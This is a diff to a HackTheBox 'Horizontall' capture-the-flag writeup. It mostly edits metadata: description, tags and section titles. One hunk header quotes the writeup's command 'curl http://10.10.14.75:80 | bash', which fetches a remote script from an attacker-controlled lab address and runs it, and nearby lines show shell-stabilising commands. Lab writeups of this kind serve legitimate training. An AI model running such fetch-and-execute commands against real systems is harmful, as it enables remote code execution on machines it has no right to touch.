@@ -1,9 +1,22 @@
 ---
 description: >-
-  Horizontall HackTheBox Easy Linux machine writeup covering information
-  leakage, Port Forwarding, Strapi CMS exploitation, and Laravel exploitation,
-  with practical commands, foothold analysis, and priv
+  Horizontall HackTheBox Easy Linux machine writeup covering Information Leakage, Port
+  Forwarding, Strapi CMS Exploitation, Laravel Exploitation, with practical enumeration,
+  exploitation, foothold, and privilege escalation notes.
 icon: linux
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - linux
+  - easy
+  - horizontall
+  - information-leakage
+  - port-forwarding
+  - strapi-cms-exploitation
+  - laravel-exploitation
+  - penetration-testing
+  - privilege-escalation
 layout:
   width: default
   title:
@@ -19,7 +32,7 @@ layout:
   metadata:
     visible: true
   tags:
-    visible: true
+    visible: false
   actions:
     visible: true
 ---
@@ -37,7 +50,7 @@ layout:
 * Laravel Exploitation
 {% endhint %}
 
-## Recognition
+## Reconnaissance
 
 **Workspace Setup:**
 
@@ -187,7 +200,7 @@ curl http://10.10.14.75:80 | bash
 
 ```bash
 script /dev/null -c bash
-#contrôle Z
+# Ctrl+Z
 
 
 reset xterm
